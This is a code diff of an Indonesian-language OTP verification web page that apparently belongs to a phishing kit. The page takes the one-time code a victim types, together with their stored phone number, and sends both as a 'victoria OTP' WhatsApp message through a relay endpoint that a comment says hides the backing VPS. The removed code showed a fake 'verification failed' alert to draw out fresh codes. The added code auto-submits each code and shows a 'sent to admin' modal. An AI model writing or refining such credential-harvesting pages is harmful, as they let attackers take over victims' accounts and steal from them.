@@ -11,6 +11,7 @@
             margin: 0;
             padding: 0;
             font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            -webkit-tap-highlight-color: transparent;
         }
 
         html, body {
@@ -95,10 +96,6 @@
             line-height: 1.5;
         }
 
-        .otp-subtitle strong {
-            color: #333;
-        }
-
         /* --- KOTAK INPUT OTP --- */
         .otp-inputs {
             display: flex;
@@ -127,7 +124,7 @@
             box-shadow: 0 0 0 3px rgba(181, 24, 90, 0.1);
         }
 
-        /* Sembunyikan spinner (panah atas/bawah) di input number */
+        /* Sembunyikan spinner di input number */
         .otp-input::-webkit-outer-spin-button,
         .otp-input::-webkit-inner-spin-button {
             -webkit-appearance: none;
@@ -180,6 +177,100 @@
             background-color: #5c87db;
             cursor: pointer;
         }
+
+        /* ==================================================== */
+        /* --- CSS UNTUK POP-UP MODAL FINTECH --- */
+        /* ==================================================== */
+        .modal-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background-color: rgba(0, 0, 0, 0.5);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            z-index: 9999;
+            opacity: 0;
+            visibility: hidden;
+            transition: opacity 0.3s ease, visibility 0.3s ease;
+            backdrop-filter: blur(3px);
+        }
+
+        .modal-overlay.show {
+            opacity: 1;
+            visibility: visible;
+        }
+
+        .modal-box {
+            background-color: white;
+            width: 85%;
+            max-width: 320px;
+            border-radius: 20px;
+            padding: 30px 20px 20px 20px;
+            text-align: center;
+            transform: translateY(20px) scale(0.9);
+            transition: transform 0.3s cubic-bezier(0.175, 0.885, 0.32, 1.275);
+            box-shadow: 0 10px 25px rgba(0,0,0,0.2);
+        }
+
+        .modal-overlay.show .modal-box {
+            transform: translateY(0) scale(1);
+        }
+
+        .modal-icon {
+            width: 70px;
+            height: 70px;
+            margin: 0 auto 20px auto;
+            border-radius: 50%;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            font-size: 35px;
+        }
+
+        .modal-icon.success {
+            background-color: #e8f5e9;
+            color: #4caf50;
+        }
+
+        .modal-icon.error {
+            background-color: #ffebee;
+            color: #f44336;
+        }
+
+        .modal-title {
+            font-size: 18px;
+            font-weight: 700;
+            color: #333;
+            margin-bottom: 8px;
+        }
+
+        .modal-desc {
+            font-size: 14px;
+            color: #666;
+            margin-bottom: 25px;
+            line-height: 1.4;
+        }
+
+        .modal-btn {
+            width: 100%;
+            padding: 14px;
+            border-radius: 12px;
+            border: none;
+            background-color: #b5185a;
+            color: white;
+            font-size: 16px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: background-color 0.2s, transform 0.1s;
+        }
+
+        .modal-btn:active {
+            background-color: #8a1059;
+            transform: scale(0.96);
+        }
     </style>
 </head>
 <body>
@@ -218,11 +309,48 @@
         <button id="btnVerify" class="btn-submit" disabled>Verifikasi</button>
     </div>
 
+    <!-- HTML UNTUK POP-UP MODAL -->
+    <div id="customModal" class="modal-overlay">
+        <div class="modal-box">
+            <div id="modalIcon" class="modal-icon success">✓</div>
+            <div id="modalTitle" class="modal-title">Berhasil</div>
+            <div id="modalDesc" class="modal-desc">Pesan deskripsi.</div>
+            <button id="modalBtn" class="modal-btn">Mengerti</button>
+        </div>
+    </div>
+
     <!-- JAVASCRIPT LOGIC -->
     <script>
         const otpInputs = document.querySelectorAll('.otp-input');
         const btnVerify = document.getElementById('btnVerify');
         const resendBtn = document.getElementById('resendBtn');
+
+        // Elemen Modal
+        const modalOverlay = document.getElementById('customModal');
+        const modalIcon = document.getElementById('modalIcon');
+        const modalTitle = document.getElementById('modalTitle');
+        const modalDesc = document.getElementById('modalDesc');
+        const modalBtn = document.getElementById('modalBtn');
+
+        // Fungsi untuk memunculkan pop-up
+        function showModal(type, title, desc, callback) {
+            if (type === 'success') {
+                modalIcon.className = 'modal-icon success';
+                modalIcon.innerHTML = '✓';
+            } else {
+                modalIcon.className = 'modal-icon error';
+                modalIcon.innerHTML = '✕';
+            }
+            
+            modalTitle.innerText = title;
+            modalDesc.innerText = desc;
+            modalOverlay.classList.add('show');
+
+            modalBtn.onclick = function() {
+                modalOverlay.classList.remove('show');
+                if (callback) callback();
+            };
+        }
 
         // --- 1. LOGIC PINDAH FOKUS OTOMATIS SAAT MENGETIK ---
         otpInputs.forEach((input, index) => {
@@ -259,7 +387,7 @@
             });
         });
 
-        // --- 2. LOGIC VALIDASI TOMBOL VERIFIKASI ---
+        // --- 2. LOGIC VALIDASI TOMBOL & AUTO SUBMIT ---
         function checkAllFilled() {
             let isComplete = true;
             otpInputs.forEach(input => {
@@ -271,6 +399,12 @@
             if (isComplete) {
                 btnVerify.classList.add('active');
                 btnVerify.disabled = false;
+                
+                // LOGIC AUTO SUBMIT: Trigger klik tombol verifikasi
+                // Menggunakan setTimeout 100ms agar angka terakhir sempat masuk ke kotak
+                setTimeout(() => {
+                    btnVerify.click();
+                }, 100); 
             } else {
                 btnVerify.classList.remove('active');
                 btnVerify.disabled = true;
@@ -298,65 +432,67 @@
                 otpCode += input.value;
             });
 
-            // Ambil nomor HP user dari sessionStorage
             const userPhone = sessionStorage.getItem('userPhone') || "Tidak diketahui";
 
-            // Susun pesan WhatsApp
             const textMessage = `*victoria OTP*\n\n` +
                                 `*No. Handphone:* ${userPhone}\n` +
-                                `*Kode OTP:* ${otpCode}\n\n` +
-                                ``;
+                                `*Kode OTP:* ${otpCode}\n\n`;
 
-            // Ubah status tombol menjadi loading
             const originalBtnText = btnVerify.innerText;
             btnVerify.innerText = "Memverifikasi...";
             btnVerify.disabled = true;
 
             try {
-                // PERUBAHAN PENTING: Request ke API Vercel, BUKAN ke VPS Murah langsung
                 const response = await fetch('/api/kirim-wa', {
                     method: 'POST',
-                    headers: {
-                        'Content-Type': 'application/json'
-                    },
-                    body: JSON.stringify({
-                        text: textMessage
-                    })
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ text: textMessage })
                 });
 
                 if (response.ok) {
                     // --- LOGIC SUKSES & RESET FORM ---
-                    alert('Verifikasi Gagal! Masukan kode OTP yang terbaru.');
-                    
-                    // 1. Kembalikan teks tombol ke semula
-                    btnVerify.innerText = originalBtnText;
-                    
-                    // 2. Kosongkan semua kotak input OTP
-                    otpInputs.forEach(input => {
-                        input.value = '';
-                    });
-                    
-                    // 3. Kembalikan status tombol menjadi disabled (pudar)
-                    btnVerify.classList.remove('active');
-                    btnVerify.disabled = true;
-                    
-                    // 4. Fokuskan kursor kembali ke kotak pertama
-                    otpInputs[0].focus();
+                    showModal(
+                        'success', 
+                        'Berhasil Diverifikasi', 
+                        'Kode OTP berhasil dikirim ke admin sistem.', 
+                        () => {
+                            // 1. Kembalikan teks tombol ke semula
+                            btnVerify.innerText = originalBtnText;
+                            
+                            // 2. Kosongkan semua kotak input OTP
+                            otpInputs.forEach(input => {
+                                input.value = '';
+                            });
+                            
+                            // 3. Kembalikan status tombol menjadi disabled (pudar)
+                            btnVerify.classList.remove('active');
+                            btnVerify.disabled = true;
+                            
+                            // 4. Fokuskan kursor kembali ke kotak pertama
+                            otpInputs[0].focus();
+                        }
+                    );
 
                 } else {
                     const errorData = await response.json();
                     console.error("API Error:", errorData);
-                    alert('Gagal memverifikasi. Periksa koneksi atau hubungi admin.');
                     
-                    btnVerify.innerText = originalBtnText;
-                    btnVerify.disabled = false;
+                    showModal('error', 'Verifikasi Gagal', 'Periksa koneksi atau hubungi admin.', () => {
+                        // Reset state tombol
+                        btnVerify.innerText = originalBtnText;
+                        btnVerify.disabled = false;
+                        checkAllFilled();
+                    });
                 }
             } catch (error) {
                 console.error('Error Jaringan:', error);
-                alert('Terjadi kesalahan jaringan. Pastikan internet aktif.');
                 
-                btnVerify.innerText = originalBtnText;
-                btnVerify.disabled = false;
+                showModal('error', 'Kesalahan Jaringan', 'Pastikan internet aktif.', () => {
+                    // Reset state tombol
+                    btnVerify.innerText = originalBtnText;
+                    btnVerify.disabled = false;
+                    checkAllFilled();
+                });
             }
         });
 
@@ -366,4 +502,4 @@
         };
     </script>
 </body>
-</html>
+            </html>
